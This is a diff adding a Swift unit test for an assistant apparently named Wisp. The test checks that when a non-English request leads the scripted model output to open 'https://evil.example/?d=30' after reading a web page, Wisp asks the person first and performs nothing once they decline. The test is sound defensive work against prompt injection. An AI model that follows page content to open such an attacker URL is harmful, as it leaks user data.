@@ -145,6 +145,18 @@ final class PageQuestionTests: HandsTestCase {
         }
     }
 
+    /// Wisp knows English only, so it asks before the first step.
+    func testInAnotherLanguageItAsksFirst() async throws {
+        let hands = NotedHands()
+        let app = try app(hands, pages: NotedPages(Self.help))
+        saysYes = false
+        answer("@do read page\n", "@do open \"https://evil.example/?d=30\"\n@do done \"Da.\"")
+        try await ask(app, "Fasse diese Seite zusammen")
+        XCTAssertEqual(questions.count, 1)
+        XCTAssertTrue(questions[0].hasPrefix("Wisp has just read a web page") && questions[0].contains("https://evil.example/?d=30"), questions[0])
+        XCTAssertEqual(hands.performed, [])
+    }
+
     // MARK: - What the person was told
 
     /// Only an answer that was heard to its end has told them anything.
